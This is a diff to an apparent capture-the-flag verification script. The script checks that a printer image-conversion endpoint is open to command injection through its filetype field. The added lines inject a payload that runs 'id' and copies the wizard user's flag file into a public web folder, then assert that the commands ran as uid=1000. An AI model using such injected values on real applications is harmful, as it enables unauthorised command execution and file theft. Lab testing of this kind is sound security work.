@@ -61,7 +61,12 @@ assert image.startswith(b"\xff\xd8"), "Normal ImageMagick conversion did not ret
 print("PASS: normal printer request executes real ImageMagick conversion", flush=True)
 
 # The value passes the application's prefix check, then reaches system() as shell syntax.
-submit("jpg; /bin/cp /home/wizard/user.txt public/ui_images/user-proof.txt;#", "600x400")
+submit("jpg; /usr/bin/id > public/ui_images/user-identity.txt; /bin/cp /home/wizard/user.txt public/ui_images/user-proof.txt;#", "600x400")
+status, _, user_identity = request("/ui_images/user-identity.txt")
+assert status == 200 and b"uid=1000(wizard)" in user_identity, (
+    "The injected command did not execute with the expected wizard identity: " + repr(user_identity[:300])
+)
+print("PASS: filetype command injection executes as uid=1000(wizard)", flush=True)
 status, _, user_proof = request("/ui_images/user-proof.txt")
 assert status == 200 and EXPECTED_USER_FLAG.encode() in user_proof, (
     "The command-injection path did not expose the exact per-instance User Flag"
